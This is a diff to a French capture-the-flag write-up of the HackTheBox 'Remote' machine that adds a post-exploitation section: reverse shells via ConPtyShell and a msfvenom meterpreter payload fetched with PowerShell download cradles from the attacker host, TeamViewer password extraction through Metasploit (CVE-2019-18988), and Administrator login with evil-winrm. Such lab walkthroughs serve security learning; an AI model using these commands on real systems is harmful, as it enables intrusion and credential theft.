@@ -189,7 +189,7 @@ adminadmin@htb.localb8be16afba8c314ad33d812f22a04991b90e2aaa{"hashAlgorithm":"SH
 [SNIP]
 ```
 
-### john on this hash
+## john on this hash
 
 ```shell
 ┌──(kali㉿kali)-[~/htb/machine/remote]
@@ -208,7 +208,7 @@ baconandcheese
 
 Après le login, j'ai pu confirmer la version de umbraco `7.12.4`
 
-### searchsploit
+## searchsploit
 
 ```shell
 ┌──(kali㉿kali)-[~/htb/machine/remote]
@@ -353,4 +353,224 @@ Mode                LastWriteTime         Length Name
 
 type user.txt	
 9139e[SNIP]063aed4b
+```
+
+## Stabilisation du shell
+
+Modification dans `mini-reverse.ps1` de `cmd.exe` en `powershell.exe` pour éviter l'érreur `'IEX' is not recognized as an internal or external command,`
+```shell
+whoami
+iis apppool\defaultapppool
+
+IEX(IWR http://10.10.15.45/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell -RemoteIp 10.10.15.45 -RemotePort 3001 -Rows 15 -Cols 214
+'IEX' is not recognized as an internal or external command,
+operable program or batch file.
+```
+
+Utilisation de la méthode 2 de https://github.com/antonioCoco/ConPtyShell#method-2
+```shell
+stty size
+nc -lvnp 3001
+Wait For connection
+ctrl+z
+stty raw -echo; fg[ENTER]
+```
+Ce qui me donne
+
+```shell
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ stty size
+15 214
+
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ nc -lvnp 3001
+listening on [any] 3001 ...
+^Z
+zsh: suspended  nc -lvnp 3001
+
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ stty raw -echo; fg
+[1]  + continued  nc -lvnp 3001
+```
+
+```shell
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ wget https://raw.githubusercontent.com/antonioCoco/ConPtyShell/master/Invoke-ConPtyShell.ps1
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ python3 -m http.server 80
+```
+
+Et enfin dans mon terminal `nc` sur le port 4444
+```shell
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.10.15.45] from (UNKNOWN) [10.129.9.168] 49693
+
+IEX(IWR http://10.10.15.45/Invoke-ConPtyShell.ps1 -UseBasicParsing); Invoke-ConPtyShell -RemoteIp 10.10.15.45 -RemotePort 3001 -Rows 15 -Cols 214
+```
+
+Et dans mon terminal sur le port 3001
+
+```powershell
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ stty raw -echo; fg
+[1]  + continued  nc -lvnp 3001
+                               connect to [10.10.15.45] from (UNKNOWN) [10.129.9.168] 49695
+
+
+Windows PowerShell
+Copyright (C) Microsoft Corporation. All rights reserved.
+
+PS C:\windows\system32\inetsrv>  
+```
+
+## Listing services
+
+`tasklist /svc`
+```Powershell
+PS C:\windows\system32\inetsrv> tasklist /svc
+Error reading or writing history file 'Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt': Access to the path 'Microsoft\Windows\PowerShell\PSReadLine' is denied.
+um
+Image Name                     PID Services                                     
+========================= ======== ============================================ 
+System Idle Process              0 N/A                                          
+System                           4 N/A                                          
+Registry                        88 N/A                                          
+smss.exe                       288 N/A   
+[SNIP]
+TeamViewer_Service.exe        2172 TeamViewer7
+[SNIP]
+```
+
+## Version TeamViewer
+
+```powershell
+PS C:\windows\system32\inetsrv> (Get-Item "C:\Program Files (x86)\TeamViewer\Version7\TeamViewer.exe").VersionInfo    
+
+ProductVersion   FileVersion      FileName
+--------------   -----------      --------
+7.0              7.0.43148.0      C:\Program Files (x86)\TeamViewer\Version7\TeamViewer.exe
+```
+
+
+## Récupération pass via TeamViewer CVE CVE-2019-18988
+```shell
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.10.15.45
+set LPORT 7777
+set ExitOnSession false
+exploit -j
+```
+```shell
+msf exploit(multi/handler) > exploit -j
+[*] Exploit running as background job 0.
+[*] Exploit completed, but no session was created.
+msf exploit(multi/handler) > 
+[*] Started reverse TCP handler on 10.10.15.45:7777 
+[*] Sending stage (262331 bytes) to 10.129.9.168
+[*] Meterpreter session 1 opened (10.10.15.45:7777 -> 10.129.9.168:49708) at 2026-12-30 21:57:25 +0100
+```
+
+```shell
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.15.45 LPORT=7777 -f psh-reflection -o m.ps1
+python3 -m http.server 80
+```
+
+```powershell
+IEX (New-Object Net.WebClient).DownloadString('http://10.10.15.45/m.ps1')
+```
+
+```shell
+┌──(kali㉿kali)-[~/htb/machine/remote]
+└─$ nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [10.10.15.45] from (UNKNOWN) [10.129.9.168] 49713
+IEX (New-Object Net.WebClient).DownloadString('http://10.10.15.45/m.ps1')
+```
+
+```shell
+msf exploit(multi/handler) > sessions ls
+
+Active sessions
+===============
+
+  Id  Name  Type                     Information                          Connection
+  --  ----  ----                     -----------                          ----------
+  3         meterpreter x64/windows  IIS APPPOOL\DefaultAppPool @ REMOTE  10.10.15.45:7777 -> 10.129.9.168:49715 (10.129.9.168)
+
+msf exploit(multi/handler) > search teamviewer
+
+Matching Modules
+================
+
+   #  Full Name                                             Disclosure Date  Rank    Check  Name
+   -  ---------                                             ---------------  ----    -----  ----
+   0  auxiliary/server/teamviewer_uri_smb_redirect          .                normal  No     TeamViewer Unquoted URI Handler SMB Redirect
+   1  post/windows/gather/credentials/teamviewer_passwords  .                normal  No     Windows Gather TeamViewer Passwords
+
+
+Interact with a module by name or index. For example info 1, use 1 or use post/windows/gather/credentials/teamviewer_passwords
+
+msf exploit(multi/handler) > use 1
+msf post(windows/gather/credentials/teamviewer_passwords) > set SESSION 3
+SESSION => 3
+msf post(windows/gather/credentials/teamviewer_passwords) > show options
+
+Module options (post/windows/gather/credentials/teamviewer_passwords):
+
+   Name          Current Setting  Required  Description
+   ----          ---------------  --------  -----------
+   SESSION       3                yes       The session to run this module on
+   WINDOW_TITLE  TeamViewer       no        Specify a title for getting the window handle, e.g. TeamViewer
+
+
+View the full module info with the info, or info -d command.
+
+msf post(windows/gather/credentials/teamviewer_passwords) > run 
+[*] Finding TeamViewer Passwords on REMOTE
+[+] Found Unattended Password: !R3m0te!
+[+] Passwords stored in: /home/kali/.msf4/loot/20261230220744_default_10.129.9.168_host.teamviewer__514241.txt
+[*] <---------------- | Using Window Technique | ---------------->
+[*] TeamViewer's language setting options are ''
+[*] TeamViewer's version is ''
+[-] Unable to find TeamViewer's process
+[*] Post module execution completed
+```
+
+```
+!R3m0te!
+```
+
+## Recherche du lastlogon
+``` powershell
+PS C:\windows\system32\inetsrv> Get-LocalUser | ft Name,Enabled,LastLogon
+Get-LocalUser | ft Name,Enabled,LastLogon
+
+Name               Enabled LastLogon            
+----               ------- ---------            
+Administrator         True 12/30/2026 3:47:45 PM
+DefaultAccount       False                      
+Guest                False                      
+WDAGUtilityAccount   False 
+```
+
+## evil-winrm SMB Remote
+```shell
+┌──(kali㉿kali)-[~]
+└─$ evil-winrm -i 10.129.9.168 -u administrator -p '!R3m0te!'
+                                        
+Evil-WinRM shell v4.1
+Info: Establishing connection to remote endpoint
+Info: Connection successful
+*Evil-WinRM* PS C:\Users\Administrator\Documents> ls
+*Evil-WinRM* PS C:\Users\Administrator> cd "C:/Users/Administrator/Desktop/"
+*Evil-WinRM* PS C:\Users\Administrator\Desktop> ls
+
+    Directory: C:\Users\Administrator\Desktop
+
+Mode                LastWriteTime         Length Name
+----                -------------         ------ ----
+-ar---       12/30/2026   3:47 PM             34 root.txt
 ```
